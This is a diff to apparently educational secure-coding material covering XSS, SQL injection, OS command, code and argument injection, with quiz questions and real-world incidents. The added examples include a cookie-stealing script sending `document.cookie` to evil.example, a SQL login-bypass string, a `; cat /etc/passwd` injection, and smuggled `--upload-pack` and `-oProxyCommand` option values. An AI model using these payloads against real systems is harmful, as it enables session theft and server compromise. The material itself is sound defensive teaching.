@@ -17,10 +17,10 @@ category: Injection
 playground: xss
 
 ## Summary
-The application puts user-controlled data into a web page without encoding it for the context it lands in (HTML body, attribute, JavaScript, URL). The browser can't tell the attacker's markup from the developer's, so it runs it.
+The app puts user-controlled data into a page without encoding it for the spot where it lands (HTML text, an attribute, a `<script>` block, a URL). The browser can't tell your markup from the attacker's, so it runs both. Example: a search page echoes `?q=<script>new Image().src='//evil.example/?c='+document.cookie</script>`, and everyone who clicks that link sends their cookies to the attacker.
 
 ## Impact
-An attacker runs JavaScript in a victim's session: stealing session tokens, performing actions as the user, rewriting the page (phishing), or logging keystrokes.
+The attacker's JavaScript runs in the victim's session: it can steal session tokens, act as the user, rewrite the page for phishing, or log keystrokes. In 2005 the Samy worm used stored XSS to spread to over a million MySpace profiles in about 20 hours. Its payload was a friend request and "samy is my hero". Real attackers are usually less sentimental.
 
 ## Prevention
 - Use a templating engine that auto-escapes by default, and don't switch it off.
@@ -33,14 +33,14 @@ Q: Which is the most reliable primary defense against XSS?
 - [ ] Blocking the word "script" in user input
 - [x] Context-aware output encoding (ideally automatic via the template engine)
 - [ ] Using HTTPS everywhere
-- [ ] Storing input in a database before displaying it
-> Blocklists are bypassed easily (e.g. `<img onerror=...>`). Encoding at output time, for the right context, neutralizes the data wherever it came from.
+- [ ] Validating input in the browser before the form is submitted
+> Blocklists lose: `<img src=x onerror=alert(1)>` never says "script". HTTPS protects data in transit, not what the page does with it, and attackers skip client-side checks by sending requests directly. Encoding at output time, for the right context, neutralizes the data no matter where it came from.
 
 Q: Data was HTML-escaped and then inserted inside a `<script>` block as a JS string. Is it safe?
 - [ ] Yes, HTML escaping covers every context
 - [x] No — JavaScript string context needs JavaScript encoding
 - [ ] Yes, as long as the page uses a CSP
-> Each context has its own special characters. HTML entities are not decoded inside `<script>` the way you'd expect, and quotes/backslashes/line breaks need JS-specific escaping.
+> Each context has its own special characters. Inside `<script>` the JavaScript parser is in charge: HTML entities aren't decoded, and an HTML escaper leaves backslashes and line breaks alone, though they can break out of a JS string. A CSP is a safety net, not a fix.
 
 # CWE-89
 rank: 2
@@ -53,10 +53,10 @@ category: Injection
 playground: sqli
 
 ## Summary
-User input is concatenated into an SQL statement, so characters like `'` or `--` change the structure of the query instead of being treated as data.
+User input is glued into an SQL string, so characters like `'` and `--` stop being data and start being SQL. Type `' OR '1'='1' --` as the user name in a login built this way and `WHERE name = '…' AND pw = '…'` becomes `WHERE name = '' OR '1'='1' --…`: always true, with the password check commented out.
 
 ## Impact
-Reading or modifying any data in the database, bypassing logins, and in some setups executing commands on the database server.
+Reading or changing any data in the database, bypassing logins, and in some setups running commands on the database server. In 2023 the Cl0p gang used one SQL injection in the MOVEit Transfer file-sharing product (CVE-2023-34362) to steal data from over 2,000 organizations.
 
 ## Prevention
 - Use parameterized queries / prepared statements for every value.
@@ -68,14 +68,14 @@ Reading or modifying any data in the database, bypassing logins, and in some set
 Q: Why do prepared statements stop SQL injection?
 - [ ] They escape quotes automatically
 - [x] The query structure is sent separately from the values, so values can never become SQL syntax
-- [ ] They encrypt the query
-> The database parses the statement with placeholders first. Parameters are bound afterwards as pure data.
+- [ ] They check each value against the column's type
+> It's not escaping: the database parses the statement with placeholders first, then binds the values as pure data. A value never passes through the SQL parser, so its quotes have nothing to break out of.
 
 Q: A user picks a column to sort by (`?sort=price`). How do you make `ORDER BY` safe?
 - [ ] Use a parameter placeholder for the column name
 - [x] Check the value against a fixed allow-list of column names
 - [ ] Remove spaces from the input
-> Placeholders only work for values, not identifiers. An allow-list guarantees only known column names reach the query.
+> Placeholders only work for values, not identifiers. Stripping spaces doesn't help either, because many databases accept comments like `/**/` in place of a space. An allow-list guarantees that only known column names reach the query.
 
 # CWE-352
 rank: 3
@@ -288,10 +288,10 @@ category: Injection
 playground: cmd
 
 ## Summary
-User input is placed into a command line that is run by a shell, so characters like `;`, `&&`, `|` or `$( )` start additional commands.
+User input ends up in a command line that a shell runs, so `;`, `&&`, `|` or `$( )` start extra commands. A "ping a host" feature that runs `ping -c 1 <host>` will happily run `ping -c 1 8.8.8.8; cat /etc/passwd` if the "host" asks it to.
 
 ## Impact
-Full command execution on the server with the application's privileges — the most actively exploited weakness on the 2025 list by KEV count.
+The attacker runs any command on the server, with the app's privileges. By KEV count, this is the most actively exploited weakness on the 2025 list. In 2024 attackers used a command injection in Palo Alto's GlobalProtect VPN (CVE-2024-3400) to get root on the very firewalls that were supposed to keep them out.
 
 ## Prevention
 - Avoid the shell: use a library API instead of calling an external program when possible.
@@ -304,12 +304,12 @@ Q: Which is safe?
 - [ ] `os.system("ping -c 1 " + host)`
 - [x] `subprocess.run(["ping", "-c", "1", "--", host])`
 - [ ] `subprocess.run("ping -c 1 " + host, shell=True)`
-> Passing an argument array without a shell means `;` and `&&` are just characters in one argument.
+> Both wrong options pass a single string to a shell, and the shell interprets `;`. With an argument array and no shell, `;` and `&&` are just characters inside one argument.
 
 Q: Even with an argv array, what can still go wrong?
 - [x] A value beginning with `-` may be read as an option (argument injection)
-- [ ] Nothing at all
-> That's why validation and the `--` end-of-options marker still matter.
+- [ ] The shell can still interpret `;` inside the value
+> No shell is involved, but the program still parses its own arguments. For `ssh`, a "hostname" like `-oProxyCommand=...` is an option that runs a command. That's why validation and the `--` end-of-options marker still matter.
 
 # CWE-94
 rank: 10
@@ -321,10 +321,10 @@ short: Code Injection
 category: Injection
 
 ## Summary
-The application builds code from user input and executes it — via `eval`, dynamic compilation, expression/template engines, or scripting hosts.
+The app builds code from user input and runs it through `eval`, dynamic compilation, expression or template engines, or scripting hosts. SQL injection lets attackers write database queries. Code injection lets them write part of your application.
 
 ## Impact
-Arbitrary code execution inside the application process.
+The attacker can run any code inside the application process and reach everything it can. The 2017 Equifax breach (about 147 million people) started with an Apache Struts bug (CVE-2017-5638): Struts evaluated an OGNL expression that attackers hid in the HTTP `Content-Type` header.
 
 ## Prevention
 - Never pass user input to `eval`, `exec`, `Function`, script engines or runtime compilers.
@@ -337,12 +337,13 @@ Q: A calculator endpoint runs `eval(expression)`. What's the right fix?
 - [ ] Block the word "import"
 - [x] Parse the expression with a restricted grammar that only allows numbers and operators
 - [ ] Wrap eval in try/catch
-> Blocklists on eval are routinely bypassed. A dedicated parser can only ever produce arithmetic.
+> Blocklists lose: attackers rebuild forbidden words at runtime (`'__imp' + 'ort__'`) or reach dangerous classes through `().__class__`. A try/catch only hides the errors. A dedicated parser can only ever produce arithmetic.
 
 Q: What's a safe way to turn the string `"[1, 2, 3]"` into a list in Python?
 - [ ] eval()
+- [ ] eval() with `__builtins__` set to an empty dict
 - [x] json.loads() or ast.literal_eval()
-> These only parse literals — they can't call functions.
+> An empty `__builtins__` is a well-known "sandbox" that is just as well known to be bypassed. `json.loads` and `ast.literal_eval` only parse literals and can't call anything.
 
 # CWE-120
 rank: 11
@@ -739,10 +740,10 @@ short: Command Injection
 category: Injection
 
 ## Summary
-The general form of command injection: input changes the meaning of a command sent to *any* interpreter — not just the OS shell, but also things like a git/ffmpeg argument list, a mail server, an LDAP or Redis command. A common modern form is *argument injection*, where input starting with `-` becomes an option.
+The general form of command injection: input changes the meaning of a command sent to *any* interpreter, not just the OS shell. That includes a `git` or `ffmpeg` argument list, an SMTP conversation, and LDAP or Redis commands. The most common modern form is *argument injection*: you avoided the shell, but input that starts with `-` is read as an option.
 
 ## Impact
-Depends on the interpreter: file reads/writes, data manipulation, or code execution (e.g. `git` options like `--upload-pack`).
+Depends on the interpreter: reading or writing files, tampering with data, or running code (e.g. `git` options like `--upload-pack`). In 2024, PHP-CGI on Windows (CVE-2024-4577) let attackers pass options to PHP by sending a soft hyphen that Windows converted into a real `-`. It reopened a 12-year-old bug (CVE-2012-1823) whose fix blocked `-` but not its lookalike.
 
 ## Prevention
 - Pass data as separate, typed arguments — never by building a command string.
@@ -754,12 +755,13 @@ Depends on the interpreter: file reads/writes, data manipulation, or code execut
 Q: `subprocess.run(["git", "clone", repo_url])` with `repo_url = "--upload-pack=touch /tmp/pwned"`. Vulnerable?
 - [x] Yes — argument injection: the value is parsed as an option
 - [ ] No — no shell is involved
-> Avoiding the shell stops shell metacharacters, but the target program still parses options. Validate and use `--`.
+> Avoiding the shell stops shell metacharacters, but `git` still parses its own options and will run whatever "upload-pack" program you name. Validate the URL and put `--` before it.
 
 Q: How does CWE-77 relate to CWE-78?
 - [x] CWE-78 (OS command injection) is a specific kind of CWE-77
+- [ ] CWE-77 is a specific kind of CWE-78
 - [ ] They're unrelated
-> CWE-77 covers injection into any command interpreter.
+> CWE-77 covers injection into any command interpreter. CWE-78 is the special case where that interpreter is the OS shell.
 
 # CWE-639
 rank: 24
